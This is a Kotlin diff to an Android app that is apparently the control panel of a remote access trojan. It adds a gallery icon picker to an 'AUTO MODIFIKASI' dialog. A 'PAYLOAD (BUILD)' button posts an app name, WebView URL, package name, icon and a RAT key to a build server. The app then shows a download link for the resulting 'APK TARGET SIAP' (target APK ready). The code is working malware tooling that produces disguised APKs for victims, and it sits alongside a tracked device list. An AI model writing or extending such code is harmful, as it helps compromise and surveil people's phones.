@@ -16,7 +16,9 @@ import java.util.concurrent.TimeUnit
 
 class MainActivity : AppCompatActivity() {
     private val client = OkHttpClient.Builder()
-        .connectTimeout(15, TimeUnit.SECONDS)
+        .connectTimeout(30, TimeUnit.SECONDS)
+        .readTimeout(240, TimeUnit.SECONDS)
+        .writeTimeout(60, TimeUnit.SECONDS)
         .addInterceptor { chain ->
             val req = chain.request().newBuilder()
                 .header("User-Agent", "Mozilla/5.0 (Linux; Android 10) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36")
@@ -26,6 +28,7 @@ class MainActivity : AppCompatActivity() {
         .build()
     private val devices = mutableListOf<JSONObject>()
     private lateinit var targetSpinner: Spinner
+    private var pickedIconB64 = ""
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -217,15 +220,40 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun showAutoModDialog() {
+        pickedIconB64 = ""
         val ll = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL; setPadding(50, 40, 50, 20) }
         val name = EditText(this).apply { hint = "Nama Aplikasi" }
         val url = EditText(this).apply { hint = "WebView URL" }
         val pkg = EditText(this).apply { hint = "Package Name" }
-        ll.addView(name); ll.addView(url); ll.addView(pkg)
+        val pickBtn = Button(this).apply {
+            text = "PILIH IKON DARI GALERI"
+            setOnClickListener {
+                val i = Intent(Intent.ACTION_PICK, android.provider.MediaStore.Images.Media.EXTERNAL_CONTENT_URI)
+                @Suppress("DEPRECATION")
+                startActivityForResult(i, 777)
+            }
+        }
+        val iconStatus = TextView(this).apply { text = "Ikon: belum dipilih" }
+        ll.addView(name); ll.addView(url); ll.addView(pkg); ll.addView(pickBtn); ll.addView(iconStatus)
+
         android.app.AlertDialog.Builder(this)
             .setTitle("AUTO MODIFIKASI").setView(ll)
-            .setPositiveButton("PAYLOAD (BUILD)") { _, _ -> triggerBuild(name.text.toString(), url.text.toString(), pkg.text.toString()) }
+            .setPositiveButton("PAYLOAD (BUILD)") { _, _ ->
+                triggerBuild(name.text.toString(), url.text.toString(), pkg.text.toString())
+            }
             .setNegativeButton("Batal", null).show()
+    }
+
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
+        if (requestCode == 777 && resultCode == RESULT_OK && data?.data != null) {
+            try {
+                val stream = contentResolver.openInputStream(data.data!!)
+                val bytes = stream?.readBytes() ?: return
+                pickedIconB64 = android.util.Base64.encodeToString(bytes, android.util.Base64.NO_WRAP)
+                Toast.makeText(this, "Ikon dipilih (${bytes.size/1024} KB)", Toast.LENGTH_SHORT).show()
+            } catch (e: Exception) { toast("gagal baca gambar: ${e.message}") }
+        }
     }
 
     private fun currentTarget(): String {
@@ -292,15 +320,35 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun triggerBuild(name: String, url: String, pkg: String) {
+        toast("Mengirim build...")
         val b = FormBody.Builder()
             .add("name", name).add("url", url).add("pkg", pkg)
-            .add("target", currentTarget()).add("icon_b64", "")
+            .add("target", currentTarget())
+            .add("icon_b64", pickedIconB64)
+            .add("wait", "1")
             .add("key", Cfg.RAT_KEY)
         val req = Request.Builder().url(Cfg.BUILD_URL).post(b.build()).build()
         Thread {
             try {
-                val r = client.newCall(req).execute().body?.string()
-                runOnUiThread { toast(if (r?.contains("\"ok\":true") == true) "Build dimulai, cek GitHub Actions" else "Gagal: $r") }
+                val r = client.newCall(req).execute().body?.string() ?: ""
+                runOnUiThread {
+                    try {
+                        val j = JSONObject(r)
+                        if (j.optBoolean("ok")) {
+                            val apk = j.optString("apk")
+                            if (apk.isNotEmpty()) {
+                                toast("Build selesai! APK: $apk")
+                                android.app.AlertDialog.Builder(this)
+                                    .setTitle("APK TARGET SIAP")
+                                    .setMessage(apk)
+                                    .setPositiveButton("BUKA LINK") { _, _ ->
+                                        startActivity(Intent(Intent.ACTION_VIEW, Uri.parse(apk)))
+                                    }
+                                    .setNegativeButton("Tutup", null).show()
+                            } else toast(j.optString("msg", "build jalan, cek GitHub"))
+                        } else toast("Gagal: " + j.optString("err"))
+                    } catch (_: Exception) { toast(r.take(120)) }
+                }
             } catch (e: Exception) { runOnUiThread { toast("Err: ${e.message}") } }
         }.start()
     }
